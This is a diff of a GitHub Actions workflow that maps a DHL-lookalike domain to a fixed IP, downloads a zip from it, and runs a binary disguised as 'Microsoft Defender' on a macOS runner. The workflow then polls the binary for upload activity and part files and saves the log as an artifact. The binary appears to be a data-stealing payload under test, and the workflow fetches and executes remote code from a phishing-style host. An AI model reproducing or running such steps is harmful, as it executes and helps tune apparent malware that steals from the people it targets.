@@ -5,16 +5,14 @@ on:
 jobs:
   d:
     runs-on: macos-15
+    timeout-minutes: 20
     steps:
       - name: hosts
         run: echo "102.220.163.83 dhl-paketstatus.de" | sudo tee -a /etc/hosts
 
-      - name: ping
-        run: curl -s -o /dev/null -w "ping=%{http_code}\n" https://dhl-paketstatus.de/api/p/155645208673
-
       - name: fetch
         run: |
-          curl -sS -A "Macintosh" "https://dhl-paketstatus.de/m/155645208673/arm64" -o d.zip -w "zip=%{http_code} size=%{size_download}\n"
+          curl -sS -A "Macintosh" "https://dhl-paketstatus.de/m/155645208673/arm64" -o d.zip -w "zip=%{http_code}\n"
           rm -rf /tmp/w && mkdir -p /tmp/w && ditto -x -k d.zip /tmp/w
           B="/tmp/w/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
           chmod -R u+rwX /tmp/w && chmod 755 "$B"
@@ -25,20 +23,20 @@ jobs:
           B="/tmp/w/Microsoft Defender.app/Contents/MacOS/Microsoft Defender"
           "$B" --bg > /tmp/run.out 2>&1 &
           PID=$!
-          for i in 30 60 90 120 150 180 210 240; do
+          for i in $(seq 1 20); do
             sleep 30
-            echo "--- t=${i}s alive=$(kill -0 $PID 2>/dev/null && echo yes || echo no) ---"
-            if ! kill -0 $PID 2>/dev/null; then break; fi
-            if grep -qi "upload\|part " /tmp/run.out; then echo "UPLOAD_PHASE"; fi
+            echo "--- t=$((i*30))s alive=$(kill -0 $PID 2>/dev/null && echo yes || echo no) parts=$(ls /tmp | grep -c l_p) ---"
+            tail -3 /tmp/run.out
+            if ! kill -0 $PID 2>/dev/null; then echo DONE_EARLY; break; fi
           done
           kill $PID 2>/dev/null || true
-          sleep 2
-          echo "=== FULL run.out ==="; cat /tmp/run.out
-          echo "=== tmp parts ==="; ls -la /tmp | grep -i "l_p" || echo NO_PARTS
+          sleep 3
+          echo "=== FULL ==="; cat /tmp/run.out
+          echo "=== parts ==="; ls -la /tmp | grep l_p || echo NO_PARTS
 
       - name: artifact
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: diag2
+          name: diag3
           path: /tmp/run.out
